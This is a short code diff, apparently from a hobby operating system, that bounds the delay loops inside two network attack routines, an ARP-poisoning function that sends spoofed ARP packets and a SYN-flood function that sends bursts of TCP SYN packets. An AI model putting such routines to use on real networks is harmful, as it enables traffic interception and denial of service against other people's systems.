@@ -1032,8 +1032,9 @@ int arp_poison(uint32_t target_ip, uint32_t spoofed_ip, int count) {
         memcpy_u8(a.tpa, tip, 4);
         uint8_t bcast[6]={0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
         eth_send(tmac[0]==0xFF?bcast:tmac, ETH_TYPE_ARP, &a, sizeof(a));
-        /* delay */
-        uint64_t s = pit_ticks(); while ((int)(pit_ticks()-s) < 20) { net_poll(); __asm__ volatile("pause"); }
+        /* delay (bounded spin: timer IRQs may be slow or missing under QEMU TCG) */
+        uint64_t s = pit_ticks();
+        for (int d = 0; d < 300000 && (int)(pit_ticks()-s) < 20; d++) { net_poll(); __asm__ volatile("pause"); }
     }
     poison_active = 0;
     return 0;
@@ -1052,7 +1053,8 @@ int syn_flood(uint32_t ip, uint16_t port, int count) {
         tcp_send_syn(ip, port, (uint16_t)(30000 + (i % 1000)), 5000 + i);
         sent++;
         if (i % 50 == 0) {
-            uint64_t s = pit_ticks(); while ((int)(pit_ticks()-s) < 2) { __asm__ volatile("pause"); }
+            uint64_t s = pit_ticks();
+            for (int d = 0; d < 30000 && (int)(pit_ticks()-s) < 2; d++) { __asm__ volatile("pause"); }
         }
     }
     flood_active = 0;
